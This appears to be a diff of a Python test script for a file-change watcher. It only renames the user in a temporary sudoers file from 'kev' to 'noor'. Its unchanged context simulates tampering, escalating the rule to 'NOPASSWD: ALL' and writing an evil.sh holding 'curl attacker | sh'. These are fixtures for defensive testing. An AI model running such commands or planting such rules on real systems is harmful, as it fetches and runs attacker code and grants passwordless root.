@@ -5,7 +5,7 @@ import time
 from pathlib import Path
 
 folder = Path(tempfile.mkdtemp())
-(folder / "sudoers").write_text("kev ALL=(ALL) ALL\n")
+(folder / "sudoers").write_text("noor ALL=(ALL) ALL\n")
 
 def digest(p):
     return hashlib.sha256(p.read_bytes()).hexdigest() if p.exists() else None
@@ -35,11 +35,11 @@ stop = threading.Event()
 thread = threading.Thread(target=watcher, args=(stop,), daemon=True)
 thread.start()
 time.sleep(0.2)
-for text in ["kev ALL=(ALL) ALL\n", "kev ALL=(ALL) ALL\n"]:      # saved twice, no real change
+for text in ["noor ALL=(ALL) ALL\n", "noor ALL=(ALL) ALL\n"]:      # saved twice, no real change
     (folder / "sudoers").write_text(text)
     time.sleep(0.05)
 time.sleep(0.5)
-(folder / "sudoers").write_text("kev ALL=(ALL) NOPASSWD: ALL\n")
+(folder / "sudoers").write_text("noor ALL=(ALL) NOPASSWD: ALL\n")
 (folder / "evil.sh").write_text("curl attacker | sh\n")
 time.sleep(0.8)
 stop.set()
